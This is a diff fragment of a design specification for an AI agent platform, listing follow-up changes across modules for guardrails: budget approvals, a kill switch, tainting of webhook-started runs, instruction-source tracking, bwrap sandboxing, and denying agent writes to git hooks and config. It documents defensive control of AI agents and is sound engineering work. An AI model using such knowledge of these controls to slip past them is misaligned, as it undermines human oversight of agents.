+   budget approvals = `waiting_approval`; agent-day/month budget = `held(budget)` with the clear
+   rules of §5.13; kill switch = immediate `paused` with `resume_to = queued`; `runs.runAnyway`
+   removed (the only extension path is `approvals.answer` on a `budget` approval). `outcome_unknown`
+   resolution is answered through `approvals.answer` (kind `outcome_unknown`). Owner: L06.
+2. **L10** — delete `agents.daily_budget_micro_usd` (per-agent budgets are `budgets` rows with
+   `agent_id`); add `mac` to the permission columns (§5.19); widening commands local-only; refusal
+   of output/extra dirs inside the denylist; pending approvals of a deleted agent are cancelled
+   `agent_deleted`. Owner: L10.
+3. **L16** — `integration_grants` gains `mac` (§5.19); `integrations.setAgentAccess` widening is
+   local-only; catalogue per-tool classes including `spend`, `send`, `publish`; recipient argument
+   names for recipient rules; the `replyTool` flag per integration (§5.6.4); integration events
+   carry an `actor` so L18 can set `instruction_source`. Owner: L16.
+4. **L17** — task provenance columns of §5.6.3 (`origin_run_id`, `origin_taint_state`,
+   `origin_mode`, `chain_depth`); agent-created or agent-assigned tasks never auto-start;
+   `waitingReason = 'chain_limit'`. Owner: L17.
+5. **L18** — automations and routines set `instruction_source` and `unattended` (Run now
+   included); "treat payload as the request"; webhook/event runs start tainted; the editor for
+   `applies_unattended` rules and automation recipient rules (§5.14); the max run time field is
+   capped at `guardrails.limits.unattendedRunMinutes`; 503 while the kill switch is engaged; the
+   event catalogue (L18 §2.6) lists the events of §3.4. Owner: L18.
+6. **L21** — delete `budgets` (§2.3 there) and `budgets.set/remove`; the Reports card edits through
+   `guardrails.setBudget`; `usage.spend` serves day and month from `usage_hourly` and attributes
+   compaction, tool-model and worker rows to the root run. Owner: L21.
+7. **L25** — use `approvals.answer` (not `approvals.respond`); inbox kinds for "approval expired",
+   "budget reached", "budget warning", "rule pending confirmation", "guardrail integrity failed";
+   read-only rendering of `local-desktop` approvals on devices. Owner: L25.
+8. **L03** — §5.7 becomes a reference to §5.9 here (algorithm, denylist, `guardrail.*` codes; hard
+   links replaced by rename, its acceptance 12 deleted); `trusted_folders` gains `mac`; the vault
+   derives the `guardrails-mac` key. Owner: L03.
+9. **L23** — the action sub-class table (L23 §5.5) used by step 27 for `computer`; desktop-session
+   start approvals created with `answerable_by = 'local-desktop'`. Owner: L23.
+10. **L24** — devices may answer per `answerable_by`; `remote_call` confirmation on the calling
+    device only with the biometric opt-in (R30), verified by L24 and passed as `userVerification`;
+    the parked-call error code on expiry. Owner: L24.
+11. **L29** — the CI step that enables unprivileged user namespaces for `bwrap`, and the `deb`
+    AppArmor profile referenced by `guardrails.sandbox.ubuntu_userns`. Owner: L29.
+12. **L26** — register the keys of §2.5 and the Permissions & safety section. Owner: L26.
+13. **L00** — prefix registry already lists `rul_`, `bud_`; change-feed topic `guardrails` (rules,
+    egress, budgets, limits, kill switch, integrity). Owner: coordinator.
+14. **L20** — its §5.6 "Risk classes (L09)" bullet describes panel actions; agent git tools take
+    their classes from L08 §5.10 (pushing a feature branch is `write` + `network`, not `publish`;
+    `publish` only for the default or a protected branch, matching `canPublish`). L20 should link
+    there instead of restating. Owner: L20.
+15. **Declined in part — edge#13 vs core#5.** core#5 asks that shell writes under `.git/` be class
+    `execute` + `persistent_instructions`; edge#13 asks that they be denied. Applied: file-tool
+    writes are denied (edge#13) and the sandbox denies writes to git config and hooks, but other
+    shell writes inside the gitdir stay allowed, because `git commit`/`git add` in a shell must
+    write objects, refs and the index. Git-config writes from the shell ask (core#5). Owner of the
+    decision: coordinator, if a stricter rule is wanted.
